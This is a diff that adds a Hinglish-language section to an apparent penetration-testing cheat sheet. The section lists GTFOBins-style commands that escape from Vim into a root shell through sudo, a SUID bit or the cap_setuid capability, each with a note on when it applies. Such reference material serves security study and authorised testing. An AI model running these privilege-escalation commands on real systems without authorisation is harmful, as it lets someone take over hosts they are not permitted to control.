@@ -56,6 +56,33 @@ sudo -l          # pehle check karo current user kya bina password sudo chala sa
 ```
 Use case: Jab limited/restricted shell mile (e.g. rbash), full TTY shell banane ke liye.
 
+### Vim Shell Escape & PrivEsc (GTFOBins)
+- **Already inside Vim:**
+  ```vim
+  :set shell=/bin/bash
+  :shell
+  ```
+  *When to use:* Jab aap already Vim ke andar ho (e.g. restricted shell se ya `sudo vim` se file kholi ho) aur seedha bash shell chahiye.
+
+- **If `sudo -l` allows `vim`:**
+  ```bash
+  sudo vim -c ':!/bin/bash'
+  sudo vim -c ':py3 import os; os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'
+  ```
+  *When to use:* Jab `sudo vim` bina password (ya password ke saath) allowed ho — pehli command quick root shell deti hai, doosri agar terminal weird/broken behave kare to reset karke clean shell deti hai.
+
+- **If `vim` has SUID bit set:**
+  ```bash
+  /usr/bin/vim -c ':py3 import os; os.execl("/bin/sh", "sh", "-p")'
+  ```
+  *When to use:* Jab `vim` SUID root ho (`-p` flag privileges preserve rakhta hai taake root UID drop na ho).
+
+- **If `vim` has `cap_setuid` capability (or Python UID switch):**
+  ```bash
+  /usr/bin/vim -c ':py3 import os; os.setuid(0); os.execl("/bin/bash", "bash")'
+  ```
+  *When to use:* Jab `vim` par `cap_setuid+ep` capability lagi ho — pehle `os.setuid(0)` se UID ko root (0) par set karta hai, phir bash shell launch karta hai.
+
 ---
 
 ## 5. Privilege Escalation Automation Tools
